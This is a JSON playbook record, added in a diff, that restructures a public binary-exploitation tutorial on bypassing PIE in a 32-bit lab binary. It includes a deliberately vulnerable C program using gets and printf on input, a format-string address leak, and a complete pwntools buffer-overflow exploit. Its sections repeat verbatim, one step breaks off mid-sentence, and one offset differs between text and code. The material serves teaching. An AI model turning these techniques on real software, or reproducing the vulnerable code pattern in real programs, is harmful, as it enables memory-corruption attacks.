@@ -1,0 +1,259 @@
+{
+  "id": "ir0nstone-cybersec-notes-10c04f73e6e3",
+  "technique_id": "TECH-7DA2AC3AD359B778",
+  "name": "PIE Bypass",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "encoding",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "{% file src=\"../../../.gitbook/assets/pie-fmtstr.zip\" caption=\"PIE + Format String - 32-bit\" %} Unlike last time, we don't get given a function. We'll have to leak it with format strings.",
+  "concept": "{% file src=\"../../../.gitbook/assets/pie-fmtstr.zip\" caption=\"PIE + Format String - 32-bit\" %} Unlike last time, we don't get given a function. We'll have to leak it with format strings.",
+  "objective": "Reproduce the documented solution for PIE Bypass and recover the flag.",
+  "prerequisites": [
+    "As last time, first we set everything up."
+  ],
+  "indicators": [
+    "The Source",
+    "Analysis",
+    "PIE Leak",
+    "PIE Leak (command 2)"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "ir0nstone/cybersec-notes",
+    "url": "https://github.com/ir0nstone/cybersec-notes/blob/9606cbb4d8cbef2cc7f33cc85e3391d218e576fa/binexp/stack/pie/pie-bypass.md",
+    "author": "ir0nstone",
+    "license": "GPL",
+    "path": "binexp/stack/pie/pie-bypass.md",
+    "commit": "9606cbb4d8cbef2cc7f33cc85e3391d218e576fa",
+    "retrieved_at": "2026-11-26T11:51:08.496864+00:00",
+    "content_sha256": "4b06be5c90f39bed90204b12d1757231cfefedb8ed43a4d2ba131e5f963f0847",
+    "usage_note": "Derived methodology; source repository license: GPL.",
+    "playbook_sha256": "92989518f6236c05466c988d573211a5ab6b6686a9e74448eb03d5b51731a25b",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 3,
+      "passed": 3,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/ir0nstone/cybersec-notes/blob/9606cbb4d8cbef2cc7f33cc85e3391d218e576fa/binexp/stack/pie/pie-bypass.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/ir0nstone/cybersec-notes/blob/9606cbb4d8cbef2cc7f33cc85e3391d218e576fa/binexp/stack/pie/pie-bypass.md"
+  ],
+  "source_repository": "ir0nstone/cybersec-notes",
+  "author": "ir0nstone",
+  "license": "GPL",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 3/3 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T11:51:08.496882+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "PIE Bypass",
+      "encoding",
+      "Unknown"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "the-source",
+      "phase": "exploitation",
+      "title": "The Source",
+      "action": "{% file src=\"../../../.gitbook/assets/pie-fmtstr.zip\" caption=\"PIE + Format String - 32-bit\" %} Unlike last time, we don't get given a function. We'll have to leak it with format strings.",
+      "purpose": "",
+      "precondition": "As last time, first we set everything up.",
+      "command": "",
+      "code": "#include \n\nvoid vuln() {\n    char buffer[20];\n\n    printf(\"What's your name?\\n\");\n    gets(buffer);\n    \n    printf(\"Nice to meet you \");\n    printf(buffer);\n    printf(\"\\n\");\n\n    puts(\"What's your message?\");\n\n    gets(buffer);\n}\n\nint main() {\n    vuln();\n\n    return 0;\n}\n\nvoid win() {\n    puts(\"PIE bypassed! Great job :D\");\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Analysis",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "analysis",
+      "phase": "analysis",
+      "title": "Analysis",
+      "action": "Everything's as we expect.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "$ ./vuln-32 \n\nWhat's your name?\n%p\nNice to meet you 0xf7f6d080\nWhat's your message?\nhello",
+      "next_step": "PIE Leak",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "pie-leak",
+      "phase": "analysis",
+      "title": "PIE Leak",
+      "action": "Now we just need a leak. Let's try a few offsets. 3rd one looks like a binary address, let's check the difference between the 3rd leak and the base address in radare2. Set a breakpoint somewhere after the format string leak \\(doesn't really matter where\\). We can see the base address is 0x565ef000 and the leaked value is 0x565f01d5. Therefore, subtracting 0x1d5 from the leaked address should give us the binary. Let's leak the value and get the base address. Now we just need to send the exploit p",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "p.recvuntil('name?\\n')\np.sendline('%3$p')\n\np.recvuntil('you ')\nelf_leak = int(p.recvline(), 16)\n\nelf.address = elf_leak - 0x11d5\nlog.success(f'PIE base: {hex(elf.address)}') # not required, but a nice check",
+      "language": "python",
+      "tool": "",
+      "expected": "$ ./vuln-32 \nWhat's your name?\n%p %p %p %p %p\nNice to meet you 0xf7eee080 (nil) 0x565d31d5 0xf7eb13fc 0x1\n...\n$ r2 -d -A vuln-32 \n\nProcess with PID 5548 started...\n= attach 5548 5548\nbin.baddr 0x565ef000\n0x565f01c9]> db 0x565f0234\n[0x565f01c9]> dc\nWhat's your name?\n%3$p\nNice to meet you 0x565f01d5",
+      "next_step": "Final Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "pie-leak-command-2",
+      "phase": "analysis",
+      "title": "PIE Leak (command 2)",
+      "action": "Now we just need a leak. Let's try a few offsets. 3rd one looks like a binary address, let's check the difference between the 3rd leak and the base address in radare2. Set a breakpoint somewhere after the format string leak \\(doesn't really matter where\\). We can see the base address is 0x565ef000 and the leaked value is 0x565f01d5. Therefore, subtracting 0x1d5 from the leaked address should give us the binary. Let's leak the value and get the base address. Now we just need to send the exploit p",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "payload = b'A' * 32\npayload += p32(elf.sym['win'])\n\np.recvuntil('message?\\n')\np.sendline(payload)\n\nprint(p.clean().decode())",
+      "language": "python",
+      "tool": "",
+      "expected": "$ ./vuln-32 \nWhat's your name?\n%p %p %p %p %p\nNice to meet you 0xf7eee080 (nil) 0x565d31d5 0xf7eb13fc 0x1\n...\n$ r2 -d -A vuln-32 \n\nProcess with PID 5548 started...\n= attach 5548 5548\nbin.baddr 0x565ef000\n0x565f01c9]> db 0x565f0234\n[0x565f01c9]> dc\nWhat's your name?\n%3$p\nNice to meet you 0x565f01d5",
+      "next_step": "Final Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "final-exploit",
+      "phase": "exploitation",
+      "title": "Final Exploit",
+      "action": "Perform the documented Final Exploit step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\nelf = context.binary = ELF('./vuln-32')\np = process()\n\np.recvuntil('name?\\n')\np.sendline('%3$p')\n\np.recvuntil('you ')\nelf_leak = int(p.recvline(), 16)\n\nelf.address = elf_leak - 0x11d5\nlog.success(f'PIE base: {hex(elf.address)}')\n\npayload = b'A' * 32\npayload += p32(elf.sym['win'])\n\np.recvuntil('message?\\n')\np.sendline(payload)\n\nprint(p.clean().decode())",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "the-source",
+      "phase": "exploitation",
+      "title": "The Source",
+      "action": "{% file src=\"../../../.gitbook/assets/pie-fmtstr.zip\" caption=\"PIE + Format String - 32-bit\" %} Unlike last time, we don't get given a function. We'll have to leak it with format strings.",
+      "purpose": "",
+      "precondition": "As last time, first we set everything up.",
+      "command": "",
+      "code": "#include \n\nvoid vuln() {\n    char buffer[20];\n\n    printf(\"What's your name?\\n\");\n    gets(buffer);\n    \n    printf(\"Nice to meet you \");\n    printf(buffer);\n    printf(\"\\n\");\n\n    puts(\"What's your message?\");\n\n    gets(buffer);\n}\n\nint main() {\n    vuln();\n\n    return 0;\n}\n\nvoid win() {\n    puts(\"PIE bypassed! Great job :D\");\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Analysis",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "analysis",
+      "phase": "analysis",
+      "title": "Analysis",
+      "action": "Everything's as we expect.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "$ ./vuln-32 \n\nWhat's your name?\n%p\nNice to meet you 0xf7f6d080\nWhat's your message?\nhello",
+      "next_step": "PIE Leak",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "pie-leak",
+      "phase": "analysis",
+      "title": "PIE Leak",
+      "action": "Now we just need a leak. Let's try a few offsets. 3rd one looks like a binary address, let's check the difference between the 3rd leak and the base address in radare2. Set a breakpoint somewhere after the format string leak \\(doesn't really matter where\\). We can see the base address is 0x565ef000 and the leaked value is 0x565f01d5. Therefore, subtracting 0x1d5 from the leaked address should give us the binary. Let's leak the value and get the base address. Now we just need to send the exploit p",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "p.recvuntil('name?\\n')\np.sendline('%3$p')\n\np.recvuntil('you ')\nelf_leak = int(p.recvline(), 16)\n\nelf.address = elf_leak - 0x11d5\nlog.success(f'PIE base: {hex(elf.address)}') # not required, but a nice check",
+      "language": "python",
+      "tool": "",
+      "expected": "$ ./vuln-32 \nWhat's your name?\n%p %p %p %p %p\nNice to meet you 0xf7eee080 (nil) 0x565d31d5 0xf7eb13fc 0x1\n...\n$ r2 -d -A vuln-32 \n\nProcess with PID 5548 started...\n= attach 5548 5548\nbin.baddr 0x565ef000\n0x565f01c9]> db 0x565f0234\n[0x565f01c9]> dc\nWhat's your name?\n%3$p\nNice to meet you 0x565f01d5",
+      "next_step": "Final Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "pie-leak-command-2",
+      "phase": "analysis",
+      "title": "PIE Leak (command 2)",
+      "action": "Now we just need a leak. Let's try a few offsets. 3rd one looks like a binary address, let's check the difference between the 3rd leak and the base address in radare2. Set a breakpoint somewhere after the format string leak \\(doesn't really matter where\\). We can see the base address is 0x565ef000 and the leaked value is 0x565f01d5. Therefore, subtracting 0x1d5 from the leaked address should give us the binary. Let's leak the value and get the base address. Now we just need to send the exploit p",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "payload = b'A' * 32\npayload += p32(elf.sym['win'])\n\np.recvuntil('message?\\n')\np.sendline(payload)\n\nprint(p.clean().decode())",
+      "language": "python",
+      "tool": "",
+      "expected": "$ ./vuln-32 \nWhat's your name?\n%p %p %p %p %p\nNice to meet you 0xf7eee080 (nil) 0x565d31d5 0xf7eb13fc 0x1\n...\n$ r2 -d -A vuln-32 \n\nProcess with PID 5548 started...\n= attach 5548 5548\nbin.baddr 0x565ef000\n0x565f01c9]> db 0x565f0234\n[0x565f01c9]> dc\nWhat's your name?\n%3$p\nNice to meet you 0x565f01d5",
+      "next_step": "Final Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "final-exploit",
+      "phase": "exploitation",
+      "title": "Final Exploit",
+      "action": "Perform the documented Final Exploit step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\nelf = context.binary = ELF('./vuln-32')\np = process()\n\np.recvuntil('name?\\n')\np.sendline('%3$p')\n\np.recvuntil('you ')\nelf_leak = int(p.recvline(), 16)\n\nelf.address = elf_leak - 0x11d5\nlog.success(f'PIE base: {hex(elf.address)}')\n\npayload = b'A' * 32\npayload += p32(elf.sym['win'])\n\np.recvuntil('message?\\n')\np.sendline(payload)\n\nprint(p.clean().decode())",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "strings",
+    "file",
+    "radare2"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T11:51:08.776001+00:00",
+  "updated_at": "2026-11-26T11:51:08.776017+00:00"
+}
